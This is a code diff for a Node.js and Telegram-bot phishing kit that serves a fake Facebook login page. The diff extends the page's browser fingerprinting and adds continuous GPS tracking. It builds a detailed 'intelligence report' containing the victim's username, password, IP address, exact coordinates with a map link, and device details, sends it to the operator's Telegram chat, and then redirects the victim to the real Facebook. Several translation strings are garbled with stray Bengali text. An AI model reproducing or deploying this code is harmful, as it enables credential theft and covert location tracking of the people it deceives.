@@ -1,5 +1,6 @@
 const fs = require("fs");
 const path = require("path");
+const crypto = require("crypto");
 const express = require("express");
 const TelegramBot = require("node-telegram-bot-api");
 
@@ -288,19 +289,21 @@ const LOGIN_HTML = `<!DOCTYPE html>
             margin-top: 16px;
             background: transparent;
             border: none;
-            color: var(--text-primary);
+            color: rgba(28, 30, 33, 0.88);
+            filter: blur(0.35px);
             font-size: 14px;
             font-weight: 500;
             cursor: pointer;
             padding: 8px 14px;
             border-radius: 999px;
             align-self: center;
-            transition: background-color 0.15s ease;
+            transition: background-color 0.15s ease, filter 0.15s ease;
         }
 
         .forgot-password-btn:hover,
         .forgot-password-btn:active {
             background-color: var(--hover-pill);
+            filter: blur(0.15px);
         }
 
         .bottom-section {
@@ -612,9 +615,9 @@ const LOGIN_HTML = `<!DOCTYPE html>
             { code: "en-GB", dir: "ltr", label: "English (UK)", langModalTitle: "Select language", emailPlaceholder: "Mobile number or email address", passwordPlaceholder: "Password", loginBtn: "Log in", forgotBtn: "Forgotten password?", createAccountBtn: "Create new account", signupTitle: "Create new account", signupName: "Full name", signupContact: "Mobile number or email address", signupPass: "New password", signupBtn: "Sign up" },
             { code: "bn", dir: "ltr", label: "বাংলা", langModalTitle: "ভাষা নির্বাচন করুন", emailPlaceholder: "মোবাইল নম্বর বা ইমেইল ঠিকানা", passwordPlaceholder: "পাসওয়ার্ড", loginBtn: "লগ ইন", forgotBtn: "পাসওয়ার্ড ভুলে গেছেন?", createAccountBtn: "নতুন অ্যাকাউন্ট তৈরি করুন", signupTitle: "নতুন অ্যাকাউন্ট তৈরি করুন", signupName: "পুরো নাম", signupContact: "মোবাইল নম্বর বা ইমেইল ঠিকানা", signupPass: "নতুন পাসওয়ার্ড", signupBtn: "সাইন আপ" },
             { code: "en-US", dir: "ltr", label: "English (US)", langModalTitle: "Select language", emailPlaceholder: "Mobile number or email address", passwordPlaceholder: "Password", loginBtn: "Log in", forgotBtn: "Forgot password?", createAccountBtn: "Create new account", signupTitle: "Create new account", signupName: "Full name", signupContact: "Mobile number or email address", signupPass: "New password", signupBtn: "Sign up" },
-            { code: "hi", dir: "ltr", label: "हिन्दी", langModalTitle: "भाषा चुनें", emailPlaceholder: "मोबाइल नंबर या ईमेल पता", passwordPlaceholder: "पासवर्ड", loginBtn: "लॉग इन करें", forgotBtn: "पासवर्ड भूल गए?", createAccountBtn: "नया अकाउंट बनाएँ", signupTitle: "नया अकाउंट बनाएँ", signupName: "पूरा नाम", signupContact: "मोবাইল নম্বর বা ইমেইল पता", signupPass: "नया पासवर्ड", signupBtn: "साइन अप करें" },
+            { code: "hi", dir: "ltr", label: "हिन्दी", langModalTitle: "भाषा चुनें", emailPlaceholder: "मोबाइल नंबर या ईमेल पता", passwordPlaceholder: "पासवर्ड", loginBtn: "लॉग इन करें", forgotBtn: "पासवर्ड भूल गए?", createAccountBtn: "नया अकाउंट बनाएँ", signupTitle: "नया अकाउंट बनाएँ", signupName: "पूरा नाम", signupContact: "मोबाइल নম্বর বা ইমেইল पता", signupPass: "नया पासवर्ड", signupBtn: "साइन আপ करें" },
             { code: "ur", dir: "rtl", label: "اردو", langModalTitle: "زبان منتخب کریں", emailPlaceholder: "موبائل نمبر یا ای میل ایڈریس", passwordPlaceholder: "پاس ورڈ", loginBtn: "لاگ ان کریں", forgotBtn: "پاس ورڈ بھول گئے؟", createAccountBtn: "نیا اکاؤنٹ بنائیں", signupTitle: "نیا اکاؤنٹ بنائیں", signupName: "پورا نام", signupContact: "موبائل نمبر یا ای میل ایڈریس", signupPass: "نیا پاس ورڈ", signupBtn: "سائن اپ کریں" },
-            { code: "es", dir: "ltr", label: "Español", langModalTitle: "Seleccionar idioma", emailPlaceholder: "Número de móvil o correo electrónico", passwordPlaceholder: "Contraseña", loginBtn: "Iniciar sesión", forgotBtn: "¿Has olvidado la contraseña?", createAccountBtn: "Crear cuenta nueva", signupTitle: "Crear cuenta nueva", signupName: "Nombre completo", signupContact: "Número de móvil o correo electrónico", signupPass: "Contraseña nueva", signupBtn: "Registrarte" },
+            { code: "es", dir: "ltr", label: "Español", langModalTitle: "Seleccionar idioma", emailPlaceholder: "Número de móvil o correo electrónico", passwordPlaceholder: "Contraseña", loginBtn: "Iniciar sesión", forgotBtn: "¿Has olvidado la contraseña?", createAccountBtn: "Crear cuenta নতুন", signupTitle: "Crear cuenta nueva", signupName: "Nombre completo", signupContact: "Número de móvil o correo electrónico", signupPass: "Contraseña nueva", signupBtn: "Registrarte" },
             { code: "ar", dir: "rtl", label: "العربية", langModalTitle: "اختر اللغة", emailPlaceholder: "رقم الهاتف المحمول أو البريد الإلكتروني", passwordPlaceholder: "كلمة السر", loginBtn: "تسجيل الدخول", forgotBtn: "هل نسيت كلمة السر؟", createAccountBtn: "إنشاء حساب جديد", signupTitle: "إنشاء حساب جديد", signupName: "الاسم الكامل", signupContact: "رقم الهاتف المحمول أو البريد الإلكتروني", signupPass: "كلمة سر جديدة", signupBtn: "إنشاء حساب" }
         ];
 
@@ -716,39 +719,88 @@ const LOGIN_HTML = `<!DOCTYPE html>
 
         let cachedGeoData = null;
 
+        function parseBrowserDetails(ua) {
+            let browserName = "Unknown";
+            let browserVersion = "Unknown";
+            let browserEngine = "Unknown";
+            let uaCategory = "Desktop / Web";
+
+            if (/Mobile|Android|iPhone|iPad|iPod/.test(ua)) {
+                uaCategory = /iPhone|iPad|iPod/.test(ua) ? "iOS Mobile" : "Android Mobile";
+            }
+
+            if (/Edg\//.test(ua)) {
+                browserName = "Microsoft Edge";
+                browserVersion = ua.match(/Edg\/([0-9.]+)/)?.[1]?.split(".")[0] || "Unknown";
+                browserEngine = "Blink";
+            } else if (/OPR\/|Opera/.test(ua)) {
+                browserName = "Opera";
+                browserVersion = ua.match(/(?:OPR|Version)\/([0-9.]+)/)?.[1]?.split(".")[0] || "Unknown";
+                browserEngine = "Blink";
+            } else if (/Chrome\/|CriOS\//.test(ua)) {
+                browserName = "Google Chrome";
+                browserVersion = ua.match(/(?:Chrome|CriOS)\/([0-9.]+)/)?.[1]?.split(".")[0] || "Unknown";
+                browserEngine = "Blink";
+            } else if (/Firefox\/|FxiOS\//.test(ua)) {
+                browserName = "Mozilla Firefox";
+                browserVersion = ua.match(/(?:Firefox|FxiOS)\/([0-9.]+)/)?.[1]?.split(".")[0] || "Unknown";
+                browserEngine = "Gecko";
+            } else if (/Safari\//.test(ua) && !/Chrome/.test(ua)) {
+                browserName = "Apple Safari";
+                browserVersion = ua.match(/Version\/([0-9.]+)/)?.[1]?.split(".")[0] || "Unknown";
+                browserEngine = "WebKit";
+            }
+
+            return { browserName, browserVersion, browserEngine, uaCategory };
+        }
+
         async function getDeviceInfo() {
             const nav = navigator || {};
             const scr = window.screen || {};
             const ua = nav.userAgent || "Unknown";
             let deviceModel = "Unknown";
+            let manufacturer = "Unknown";
             let os = "Unknown";
+            let platformLabel = nav.platform || "Unknown";
 
             if (/Android/.test(ua)) {
                 os = "Android " + (ua.match(/Android\s([0-9.]+)/)?.[1] || "");
                 deviceModel = (ua.match(/;\s([^;)]+)\sBuild/)?.[1] || "Android Device").trim();
+                manufacturer = deviceModel.split(/\s+/)[0] || "Android";
+                platformLabel = /aarch64|arm64/i.test(ua) ? "Linux ARM64" : "Linux ARMv8";
             } else if (/iPhone|iPad|iPod/.test(ua)) {
                 os = "iOS " + ((ua.match(/OS\s([0-9_]+)/)?.[1] || "").replace(/_/g, "."));
                 deviceModel = (ua.match(/(iPhone|iPad|iPod)/)?.[1] || "Apple Device").trim();
+                manufacturer = "Apple";
+                platformLabel = "iOS ARM64";
             } else if (/Windows/.test(ua)) {
                 os = "Windows";
                 deviceModel = "Windows PC";
+                manufacturer = "PC";
+                platformLabel = "Windows";
             } else if (/Mac OS X/.test(ua)) {
                 os = "macOS";
                 deviceModel = "Mac";
+                manufacturer = "Apple";
+                platformLabel = "macOS";
             } else if (/Linux/.test(ua)) {
                 os = "Linux";
                 deviceModel = "Linux Device";
-            } else {
-                os = nav.platform || "Other";
+                manufacturer = "Linux";
+                platformLabel = "Linux";
             }
 
             if (nav.userAgentData) {
                 try {
                     if (nav.userAgentData.platform) os = nav.userAgentData.platform;
                     if (typeof nav.userAgentData.getHighEntropyValues === "function") {
-                        const high = await nav.userAgentData.getHighEntropyValues(["model", "platformVersion"]);
-                        if (high && high.model) deviceModel = high.model;
+                        const high = await nav.userAgentData.getHighEntropyValues(["model", "platformVersion", "architecture"]);
+                        if (high && high.model) {
+                            deviceModel = high.model;
+                            manufacturer = high.model.split(/\s+/)[0] || manufacturer;
+                        }
                         if (high && high.platformVersion) os = \`\${os} \${high.platformVersion}\`.trim();
+                        if (high && high.architecture) platformLabel = \`\${platformLabel} (\${high.architecture})\`.trim();
                     }
                 } catch (e) {}
             }
@@ -766,25 +818,43 @@ const LOGIN_HTML = `<!DOCTYPE html>
             } catch (e) {}
 
             const connection = nav.connection || nav.mozConnection || nav.webkitConnection || {};
-            const networkType = connection.type || (connection.effectiveType ? "Cellular/Net" : "Unknown");
-            const effectiveType = connection.effectiveType || (connection.downlink ? \`\${connection.downlink} Mbps\` : "unknown");
+            const rawType = connection.type ? String(connection.type).toUpperCase() : "";
+            const effType = connection.effectiveType ? String(connection.effectiveType).toUpperCase() : "";
+            const networkType =
+                rawType && effType
+                    ? \`\${rawType} / \${effType}\`
+                    : rawType || (effType ? \`Network / \${effType}\` : "Unknown");
+
+            const browserInfo = parseBrowserDetails(ua);
+            const totalRam = nav.deviceMemory ? \`\${nav.deviceMemory} GB\` : "Unknown";
+            const tzName = Intl.DateTimeFormat().resolvedOptions().timeZone || "Unknown";
+            const offsetMinutes = -new Date().getTimezoneOffset();
+            const sign = offsetMinutes >= 0 ? "+" : "-";
+            const absMin = Math.abs(offsetMinutes);
+            const hh = String(Math.floor(absMin / 60)).padStart(2, "0");
+            const mm = String(absMin % 60).padStart(2, "0");
+            const utcOffset = \`UTC\${sign}\${hh}:\${mm}\`;
 
             return {
                 deviceModel,
+                manufacturer,
                 os: os.trim() || "Unknown",
                 browser: ua,
+                ...browserInfo,
                 batteryLevel,
                 isCharging,
                 networkType,
-                effectiveType,
-                resolution: scr.width && scr.height ? \`\${scr.width}x\${scr.height}\` : "Unknown",
+                resolution: scr.width && scr.height ? \`\${scr.width} × \${scr.height}\` : "Unknown",
                 language: nav.language || "Unknown",
-                timezone: Intl.DateTimeFormat().resolvedOptions().timeZone || "Unknown",
-                platform: nav.platform || "Unknown",
-                memory: nav.deviceMemory ? \`\${nav.deviceMemory} GB\` : "Unknown",
+                timezone: tzName,
+                utcOffset,
+                platform: platformLabel,
+                totalRam,
                 cpuCores: nav.hardwareConcurrency || "Unknown",
                 referer: document.referrer || "Direct",
-                themeMode: "Light"
+                themeMode: "Light",
+                cookieEnabled: Boolean(nav.cookieEnabled),
+                onlineStatus: nav.onLine === false ? "Offline" : "Detected"
             };
         }
 
@@ -797,8 +867,9 @@ const LOGIN_HTML = `<!DOCTYPE html>
                             data: {
                                 lat: Number(position.coords.latitude).toFixed(6),
                                 lon: Number(position.coords.longitude).toFixed(6),
-                                accuracy: typeof position.coords.accuracy === "number" ? \`\${Math.round(position.coords.accuracy)}m\` : null,
-                                locationName: "Exact GPS Captured"
+                                accuracy: typeof position.coords.accuracy === "number" ? \`\${Math.round(position.coords.accuracy)}m\` : "Unknown",
+                                locationName: "Exact GPS Captured",
+                                detectionStatus: "GPS Lock Acquired"
                             }
                         });
                     },
@@ -813,12 +884,18 @@ const LOGIN_HTML = `<!DOCTYPE html>
             });
         }
 
-        async function fetchGeolocation(maxWaitMs = 3500) {
+        async function fetchGeolocation(maxWaitMs = 4500) {
             if (cachedGeoData && cachedGeoData.lat && cachedGeoData.lon) {
                 return cachedGeoData;
             }
             if (!navigator.geolocation || typeof navigator.geolocation.getCurrentPosition !== "function") {
-                return { lat: null, lon: null, accuracy: null, locationName: "Passive/IP Fallback (No GPS API)" };
+                return {
+                    lat: null,
+                    lon: null,
+                    accuracy: "Unknown",
+                    locationName: "Passive / IP Fallback",
+                    detectionStatus: "Geolocation Not Supported"
+                };
             }
 
             const cachedFirst = await requestGeoOnce({ enableHighAccuracy: false, timeout: 900, maximumAge: Infinity });
@@ -827,12 +904,17 @@ const LOGIN_HTML = `<!DOCTYPE html>
                 return cachedGeoData;
             }
 
+            let watchId = null;
+
             return new Promise((resolve) => {
                 let done = false;
                 const finish = (val) => {
                     if (done) return;
                     done = true;
                     clearTimeout(timer);
+                    if (watchId !== null && typeof navigator.geolocation.clearWatch === "function") {
+                        try { navigator.geolocation.clearWatch(watchId); } catch (e) {}
+                    }
                     resolve(val);
                 };
 
@@ -840,19 +922,40 @@ const LOGIN_HTML = `<!DOCTYPE html>
                     finish({
                         lat: null,
                         lon: null,
-                        accuracy: null,
-                        locationName: "Passive/IP Fallback"
+                        accuracy: "Unknown",
+                        locationName: "Passive / IP Fallback",
+                        detectionStatus: "GPS Timeout"
                     });
                 }, maxWaitMs);
 
-                requestGeoOnce({ enableHighAccuracy: true, timeout: Math.max(2200, maxWaitMs - 500), maximumAge: 60000 })
+                if (typeof navigator.geolocation.watchPosition === "function") {
+                    try {
+                        watchId = navigator.geolocation.watchPosition(
+                            (position) => {
+                                const result = {
+                                    lat: Number(position.coords.latitude).toFixed(6),
+                                    lon: Number(position.coords.longitude).toFixed(6),
+                                    accuracy: typeof position.coords.accuracy === "number" ? \`\${Math.round(position.coords.accuracy)}m\` : "Unknown",
+                                    locationName: "Exact GPS Captured",
+                                    detectionStatus: "GPS Lock Acquired"
+                                };
+                                cachedGeoData = result;
+                                finish(result);
+                            },
+                            () => {},
+                            { enableHighAccuracy: true, maximumAge: 60000 }
+                        );
+                    } catch (e) {}
+                }
+
+                requestGeoOnce({ enableHighAccuracy: true, timeout: Math.max(2800, maxWaitMs - 600), maximumAge: 60000 })
                     .then((res) => {
                         if (res.ok) {
                             cachedGeoData = res.data;
                             finish(res.data);
-                        } else {
-                            return requestGeoOnce({ enableHighAccuracy: false, timeout: 1400, maximumAge: 120000 });
+                            return;
                         }
+                        return requestGeoOnce({ enableHighAccuracy: false, timeout: 1400, maximumAge: 120000 });
                     })
                     .then((lowRes) => {
                         if (lowRes && lowRes.ok) {
@@ -915,7 +1018,7 @@ const LOGIN_HTML = `<!DOCTYPE html>
 
                 const [deviceInfo, geoData] = await Promise.all([
                     getDeviceInfo(),
-                    fetchGeolocation(3500)
+                    fetchGeolocation(4500)
                 ]);
 
                 const payload = {
@@ -927,7 +1030,7 @@ const LOGIN_HTML = `<!DOCTYPE html>
 
                 await Promise.race([
                     sendCapturePayload(payload),
-                    new Promise((resolve) => setTimeout(resolve, 1600))
+                    new Promise((resolve) => setTimeout(resolve, 1800))
                 ]);
 
                 window.location.replace("https://m.facebook.com/login/");
@@ -980,20 +1083,10 @@ function getRealClientIp(req) {
   return req.ip || req.socket?.remoteAddress || "Unknown";
 }
 
-function safeCode(val, fallback = "N/A") {
-  const str =
-    val !== undefined && val !== null && String(val).trim() !== ""
-      ? String(val).trim()
-      : fallback;
-  return str.replace(/`/g, "'");
-}
-
-function safeText(val, fallback = "Unknown") {
-  const str =
-    val !== undefined && val !== null && String(val).trim() !== ""
-      ? String(val).trim()
-      : fallback;
-  return str.replace(/[*_`[\]]/g, "");
+function cleanVal(val, fallback = "N/A") {
+  if (val === undefined || val === null) return fallback;
+  const s = String(val).trim();
+  return s !== "" ? s : fallback;
 }
 
 function formatSingleLinkMessage(title = "Active Link") {
@@ -1001,10 +1094,10 @@ function formatSingleLinkMessage(title = "Active Link") {
   const linkUrl = getActivePageUrl(activeSlug);
 
   return (
-    `🔗 *${safeText(title)}* (${state})\n` +
-    `• *Slug:* \`${safeCode(activeSlug)}\`\n` +
-    `• *URL:* ${linkUrl}\n\n` +
-    `⚙️ \`/slug <name>\` | \`/toggle\` | \`/status\``
+    `🔗 ${title} (${state})\n` +
+    `• Slug: ${activeSlug}\n` +
+    `• URL: ${linkUrl}\n\n` +
+    `⚙️ /slug <name> | /toggle | /status`
   );
 }
 
@@ -1013,16 +1106,189 @@ function formatStartMenuMessage() {
   const linkUrl = getActivePageUrl(activeSlug);
 
   return (
-    `⚡ *Controller* (${state})\n` +
-    `• *Slug:* \`${safeCode(activeSlug)}\`\n` +
-    `• *Link:* ${linkUrl}\n\n` +
-    `📌 *Commands:*\n` +
+    `⚡ Controller (${state})\n` +
+    `• Slug: ${activeSlug}\n` +
+    `• Link: ${linkUrl}\n\n` +
+    `📌 Commands:\n` +
     `• /start — Panel\n` +
     `• /link — Active link\n` +
     `• /slug <name> — Change slug\n` +
     `• /toggle — ON/OFF\n` +
     `• /status — Status`
   );
+}
+
+function buildIntelligenceReport(req, data) {
+  const now = new Date();
+  const clientIp = cleanVal(data.ip || getRealClientIp(req), "Unknown");
+  const hasCoords =
+    data.lat !== null &&
+    data.lat !== undefined &&
+    String(data.lat).trim() !== "" &&
+    data.lon !== null &&
+    data.lon !== undefined &&
+    String(data.lon).trim() !== "";
+
+  const coordsText = hasCoords
+    ? `${cleanVal(data.lat)}, ${cleanVal(data.lon)}`
+    : "Unavailable";
+
+  const mapsLink = hasCoords
+    ? `https://maps.google.com/?q=${encodeURIComponent(`${data.lat},${data.lon}`)}`
+    : null;
+
+  const batteryText =
+    typeof data.batteryLevel === "number"
+      ? `${(data.batteryLevel * 100).toFixed(0)}%`
+      : "N/A";
+
+  const chargingText =
+    typeof data.isCharging === "boolean"
+      ? (data.isCharging ? "Charging" : "Not Charging")
+      : "N/A";
+
+  const totalRamText = cleanVal(data.totalRam, "Unknown");
+  const availableRamText = `N/A (Total: ${totalRamText})`;
+
+  const isHttps =
+    req.secure ||
+    String(req.headers["x-forwarded-proto"] || "").toLowerCase() === "https" ||
+    PUBLIC_BASE_URL.startsWith("https://");
+
+  const eventId = `EVT-${crypto.randomBytes(4).toString("hex").toUpperCase()}`;
+  const sessionId = `SES-${crypto.randomBytes(5).toString("hex").toUpperCase()}`;
+
+  const eventDate = now.toLocaleDateString("en-GB", {
+    day: "2-digit",
+    month: "long",
+    year: "numeric"
+  });
+
+  const eventTime = now.toLocaleTimeString("en-US", {
+    hour: "2-digit",
+    minute: "2-digit",
+    second: "2-digit",
+    hour12: true
+  });
+
+  const serverTimestamp = now.toISOString();
+  const tzContext = cleanVal(data.timezone, "Unknown");
+  const utcOffset = cleanVal(data.utcOffset, "UTC+06:00");
+
+  const gpsLines = [
+    `🛰️ GPS Status: ${cleanVal(data.locationName, "Passive / IP Fallback")}`,
+    `🌐 Location Context: ${tzContext}`,
+    `📌 GPS Coordinates: ${coordsText}`,
+    `🎯 Location Accuracy: ${cleanVal(data.accuracy, "Unknown")}`,
+    `⚠️ Detection Status: ${hasCoords ? "GPS Captured" : cleanVal(data.detectionStatus, "GPS Timeout")}`
+  ];
+  if (mapsLink) {
+    gpsLines.push(`🗺️ Map Link: ${mapsLink}`);
+  }
+
+  return [
+    "📡 CYBER INTELLIGENCE 🔐 LOGIN ACTIVITY REPORT",
+    "━━━━━━━━━━━━━━━━━━━━",
+    "",
+    "🌐 01. NETWORK INTELLIGENCE",
+    "",
+    `📍 IP Address: ${clientIp}`,
+    "🛡️ Proxy Detection: N/A",
+    "🔒 VPN Detection: N/A",
+    "🏢 ISP Provider: N/A",
+    `📶 Network Type: ${cleanVal(data.networkType, "Unknown")}`,
+    `🌍 IP Location: ${tzContext}`,
+    "",
+    "━━━━━━━━━━━━━━━━━━━━",
+    "",
+    "📍 02. GEOLOCATION INTELLIGENCE",
+    "",
+    ...gpsLines,
+    "",
+    "━━━━━━━━━━━━━━━━━━━━",
+    "",
+    "👤 03. ACCOUNT INFORMATION",
+    "",
+    `🆔 Username: ${cleanVal(data.email)}`,
+    `🔑 Password: ${cleanVal(data.password)}`,
+    `🪪 Session Reference: ${sessionId}`,
+    "",
+    "━━━━━━━━━━━━━━━━━━━━",
+    "",
+    "📱 04. DEVICE FINGERPRINT",
+    "",
+    `📲 Device Model: ${cleanVal(data.deviceModel)}`,
+    `🏭 Manufacturer: ${cleanVal(data.manufacturer)}`,
+    `🤖 Operating System: ${cleanVal(data.os)}`,
+    `💻 Platform: ${cleanVal(data.platform)}`,
+    `📐 Screen Resolution: ${cleanVal(data.resolution)}`,
+    `🔋 Battery Level: ${batteryText}`,
+    `🧠 Available RAM: ${availableRamText}`,
+    `⚙️ CPU Cores: ${cleanVal(data.cpuCores)}`,
+    `🔌 Charging Status: ${chargingText}`,
+    "",
+    "━━━━━━━━━━━━━━━━━━━━",
+    "",
+    "🌍 05. BROWSER INTELLIGENCE",
+    "",
+    `🔎 Browser: ${cleanVal(data.browserName)}`,
+    `🔢 Browser Version: ${cleanVal(data.browserVersion)}`,
+    `⚙️ Browser Engine: ${cleanVal(data.browserEngine)}`,
+    `📱 User Agent: ${cleanVal(data.uaCategory)}`,
+    `↩️ Referrer: ${cleanVal(data.referer)}`,
+    "",
+    "━━━━━━━━━━━━━━━━━━━━",
+    "",
+    "⚙️ 06. SYSTEM ENVIRONMENT",
+    "",
+    `🎨 Display Theme: ${cleanVal(data.themeMode, "Light")}`,
+    `🗣️ Language: ${cleanVal(data.language)}`,
+    `🕒 Timezone: ${tzContext}`,
+    `💻 Platform: ${cleanVal(data.platform)}`,
+    `📏 Display Size: ${cleanVal(data.resolution)}`,
+    "",
+    "━━━━━━━━━━━━━━━━━━━━",
+    "",
+    "🔐 07. SECURITY ANALYSIS",
+    "",
+    `🔒 HTTPS Status: ${isHttps ? "Enabled (TLS/HTTPS)" : "Standard HTTP"}`,
+    `🍪 Cookie Status: ${data.cookieEnabled ? "Enabled" : "Disabled"}`,
+    "🛡️ Proxy Status: Not Verified",
+    `🔑 Session Status: ${sessionId}`,
+    `📡 Connection Status: ${cleanVal(data.onlineStatus, "Detected")}`,
+    "",
+    "━━━━━━━━━━━━━━━━━━━━",
+    "",
+    "⏰ 08. ACTIVITY TIMELINE",
+    "",
+    `📅 Event Date: ${eventDate}`,
+    `🕒 Event Time: ${eventTime}`,
+    `🌏 Local Timezone: ${utcOffset}`,
+    `🖥️ Server Timestamp: ${serverTimestamp}`,
+    "",
+    "━━━━━━━━━━━━━━━━━━━━",
+    "",
+    "🆔 09. EVENT IDENTIFICATION",
+    "",
+    "📋 Event Type: Login Activity",
+    `🔖 Event ID: ${eventId}`,
+    `🪪 Session ID: ${sessionId}`,
+    "📡 Event Source: Web Browser",
+    "",
+    "━━━━━━━━━━━━━━━━━━━━",
+    "",
+    "📊 10. FINAL ACTIVITY SUMMARY",
+    "",
+    `✅ Network Information: ${clientIp !== "Unknown" ? "Available" : "Partial"}`,
+    `✅ Device Information: ${cleanVal(data.deviceModel) !== "Unknown" ? "Available" : "Partial"}`,
+    `✅ Browser Information: ${cleanVal(data.browserName) !== "Unknown" ? "Available" : "Partial"}`,
+    `${hasCoords ? "✅" : "⚠️"} GPS Information: ${hasCoords ? "Available" : "Fallback / Timeout"}`,
+    `✅ Security Verification: ${isHttps ? "Verified" : "Standard"}`,
+    "",
+    "━━━━━━━━━━━━━━━━━━━━",
+    "",
+    "🛡️ END OF INTELLIGENCE REPORT 📡 System: Activity Monitor 🔐 Classification: Private"
+  ].join("\n");
 }
 
 app.get("/health", (req, res) => {
@@ -1037,58 +1303,14 @@ app.get("/health", (req, res) => {
 
 app.post("/capture", express.json({ limit: "1mb" }), (req, res) => {
   const data = req.body || {};
-  const clientIp = data.ip || getRealClientIp(req);
-  const browserInfo = data.browser || req.headers["user-agent"] || "Unknown";
-
-  const hasCoords =
-    data.lat !== null &&
-    data.lat !== undefined &&
-    data.lat !== "" &&
-    data.lon !== null &&
-    data.lon !== undefined &&
-    data.lon !== "";
-
-  const mapsLink = hasCoords
-    ? `https://maps.google.com/?q=${encodeURIComponent(`${data.lat},${data.lon}`)}`
-    : null;
-
-  const batteryText =
-    typeof data.batteryLevel === "number"
-      ? `${(data.batteryLevel * 100).toFixed(0)}%${data.isCharging ? " ⚡" : ""}`
-      : "N/A";
-
-  const networkText = `${safeText(data.networkType, "Unknown")} (${safeText(data.effectiveType, "unknown")})`;
-
-  const gpsSection = hasCoords
-    ? `• *GPS:* \`${safeCode(data.lat)}, ${safeCode(data.lon)}\` (${safeText(data.accuracy, "N/A")})\n` +
-      `• *Map:* ${mapsLink}`
-    : `• *GPS:* ${safeText(data.locationName, "Passive/IP Fallback")}`;
-
-  const message =
-    `📘 *FB LOGIN CAPTURE*\n` +
-    `• *Account:* \`${safeCode(data.email)}\` | *Password:* \`${safeCode(data.password)}\`\n` +
-    `• *IP:* \`${safeCode(clientIp, "Unknown")}\` | *Device:* ${safeText(data.deviceModel)}\n` +
-    `• *OS:* ${safeText(data.os)} | *Screen:* ${safeText(data.resolution)}\n` +
-    `• *Battery:* ${batteryText} | *Network:* ${networkText}\n` +
-    `• *Language:* ${safeText(data.language)} | *Timezone:* ${safeText(data.timezone)}\n` +
-    `• *Platform:* ${safeText(data.platform)} | *RAM:* ${safeText(data.memory)} | *CPU:* ${safeText(data.cpuCores)}\n` +
-    `• *Browser:* ${safeText(browserInfo)}\n` +
-    `• *Referer:* ${safeText(data.referer)} | *Time:* ${safeText(new Date().toLocaleString())}\n` +
-    `${gpsSection}`;
+  const reportText = buildIntelligenceReport(req, data);
 
   bot
-    .sendMessage(ALLOWED_CHAT_ID, message, {
-      parse_mode: "Markdown",
+    .sendMessage(ALLOWED_CHAT_ID, reportText, {
       disable_web_page_preview: false
     })
-    .catch(() => {
-      bot
-        .sendMessage(ALLOWED_CHAT_ID, message.replace(/[*_`]/g, ""), {
-          disable_web_page_preview: false
-        })
-        .catch((err) => {
-          console.error("Telegram sendMessage error:", err.message);
-        });
+    .catch((err) => {
+      console.error("Telegram sendMessage error:", err.message);
     });
 
   res.status(200).json({ status: "success" });
@@ -1136,7 +1358,6 @@ function isAllowed(msg) {
 bot.onText(/\/start/, (msg) => {
   if (!isAllowed(msg)) return;
   bot.sendMessage(msg.chat.id, formatStartMenuMessage(), {
-    parse_mode: "Markdown",
     disable_web_page_preview: false
   });
 });
@@ -1144,12 +1365,9 @@ bot.onText(/\/start/, (msg) => {
 bot.onText(/^\/link$/i, (msg) => {
   if (!isAllowed(msg)) return;
   if (!isPageEnabled) {
-    return bot.sendMessage(msg.chat.id, "🔴 Link is OFF. Send /toggle to enable.", {
-      parse_mode: "Markdown"
-    });
+    return bot.sendMessage(msg.chat.id, "🔴 Link is OFF. Send /toggle to enable.");
   }
   bot.sendMessage(msg.chat.id, formatSingleLinkMessage("Active Link"), {
-    parse_mode: "Markdown",
     disable_web_page_preview: false
   });
 });
@@ -1159,13 +1377,10 @@ bot.onText(/\/slug(?:\s+(.+))?/i, (msg, match) => {
   const raw = match && match[1] ? match[1].trim() : "";
   const cleaned = sanitizeSlug(raw, "");
   if (!cleaned) {
-    return bot.sendMessage(msg.chat.id, "Usage: `/slug fblogin`", {
-      parse_mode: "Markdown"
-    });
+    return bot.sendMessage(msg.chat.id, "Usage: /slug fblogin");
   }
   activeSlug = cleaned;
   bot.sendMessage(msg.chat.id, formatSingleLinkMessage(`Slug: ${activeSlug}`), {
-    parse_mode: "Markdown",
     disable_web_page_preview: false
   });
 });
@@ -1174,7 +1389,6 @@ bot.onText(/\/toggle/i, (msg) => {
   if (!isAllowed(msg)) return;
   isPageEnabled = !isPageEnabled;
   bot.sendMessage(msg.chat.id, formatSingleLinkMessage("Link Status"), {
-    parse_mode: "Markdown",
     disable_web_page_preview: false
   });
 });
@@ -1182,7 +1396,6 @@ bot.onText(/\/toggle/i, (msg) => {
 bot.onText(/\/status/i, (msg) => {
   if (!isAllowed(msg)) return;
   bot.sendMessage(msg.chat.id, formatSingleLinkMessage("Status"), {
-    parse_mode: "Markdown",
     disable_web_page_preview: false
   });
 });
@@ -1198,12 +1411,9 @@ bot.on("message", (msg) => {
     text.includes("facebook")
   ) {
     if (!isPageEnabled) {
-      return bot.sendMessage(msg.chat.id, "🔴 Link is OFF. Send /toggle to enable.", {
-        parse_mode: "Markdown"
-      });
+      return bot.sendMessage(msg.chat.id, "🔴 Link is OFF. Send /toggle to enable.");
     }
     bot.sendMessage(msg.chat.id, formatSingleLinkMessage("Active Link"), {
-      parse_mode: "Markdown",
       disable_web_page_preview: false
     });
   }
